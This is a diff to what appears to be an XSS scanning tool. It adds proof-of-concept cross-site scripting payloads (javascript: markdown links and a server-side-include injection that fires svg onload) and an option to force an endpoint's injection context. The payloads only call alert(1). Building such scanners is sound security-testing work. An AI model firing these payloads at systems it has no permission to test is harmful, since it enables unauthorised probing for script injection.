@@ -128,6 +128,14 @@ PAYLOADS = {
         '<x:script xmlns:x="http://www.w3.org/1999/xhtml">alert(1)</x:script>',
         '<_:script xmlns:_="http://www.w3.org/1999/xhtml" src="data:,alert(1)"/>',
     ],
+    "markdown": [
+        "[click](javascript:alert(1))",
+        "[click]:javascript:alert(1)",
+        "<javascript:alert(1)>",
+    ],
+    "ssi": [
+        '<<!--#set var="x" value="svg onload=alert(1)"--><!--#echo var="x"-->>',
+    ],
     "json": [
         '"--><svg onload=alert(1)><!--',
         '"1=\'><svg onload=alert(1)>',
@@ -387,7 +395,13 @@ def run(targets: List[str], xss_context: str = None, auth_token: str = None,
                       f"{ctype.split(';')[0]}, not an HTML/XML/JS document",
                       flush=True)
                 continue
-            ctx = classify(resp.text, marker)
+            forced = endpoint.get("context")
+            if forced:
+                ctx = {"context": forced, "tag": "", "quote": "",
+                       "executable": True,
+                       "detail": f"forced {forced} context"}
+            else:
+                ctx = classify(resp.text, marker)
             if not ctx:
                 print(f"[skip] xss_context: {method} {param}: context unknown",
                       flush=True)
